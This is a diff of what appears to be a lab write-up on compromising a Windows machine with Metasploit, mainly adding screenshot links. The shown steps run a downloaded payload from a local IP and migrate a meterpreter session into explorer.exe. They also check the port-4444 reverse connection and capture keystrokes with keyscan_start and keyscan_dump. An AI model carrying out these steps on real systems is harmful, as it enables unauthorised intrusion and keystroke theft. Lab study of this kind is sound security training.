@@ -85,12 +85,14 @@ http://192.168.1.2/fun.exe  ( Replace IP address appropriately)
 The file "fun.exe" downloads. 
 ## OUTPUT:
 
+<img width="868" height="679" alt="image" src="https://github.com/user-attachments/assets/ae06e21c-3d9a-4f80-9dd4-130b3b326c07" />
 
 
 
 Bypass any warning boxes, double-click the file, and allow it to run.
 ## OUTPUT:
 
+<img width="817" height="612" alt="image" src="https://github.com/user-attachments/assets/031857d1-f730-4b21-9d3c-f4b55f1f4b1b" />
 
 
 On kali/parrot give the command exploit
@@ -115,6 +117,7 @@ At the meterpreter > prompt, execute this command:
 migrate -N explorer.exe
 ## OUTPUT:
 
+<img width="2816" height="352" alt="image" src="https://github.com/user-attachments/assets/e79e66ba-5023-4c80-b256-40a97499c6e5" />
 
 at meterpreter > prompt, execute this command:
 netstat
@@ -122,22 +125,23 @@ A list of network connections appears, including one to a remote port of 4444, a
 Notice the "PID/Program name" value for this connection, which is redacted 
 ## OUTPUT:
 
+<img width="456" height="362" alt="image" src="https://github.com/user-attachments/assets/a19ffd39-f276-42ee-8900-fd84de82d806" />
+
+
 
 
 Post Exploitation
 The target is now owned. Following are meterpreter commands for key capturing in the target machine
 keyscan_start	Begins capturing keys typed in the target. On the Windows target, open Notepad and type in some text, such as your name.
 ## OUTPUT:
+<img width="2816" height="352" alt="image" src="https://github.com/user-attachments/assets/6c8390d8-fd6b-4f3f-a928-0fdf26a91dbe" />
 
 
 
 
 keyscan_dump	Shows the keystrokes captured so far
 ## OUTPUT:
-
-
-## RESULT:
-The Metasploit framework is  used to compromise windows and is examined successfully.
+<img width="1842" height="544" alt="image" src="https://github.com/user-attachments/assets/454fe2c7-62a6-4cae-b556-ba38079a18c2" />
 
 
 ## RESULT:
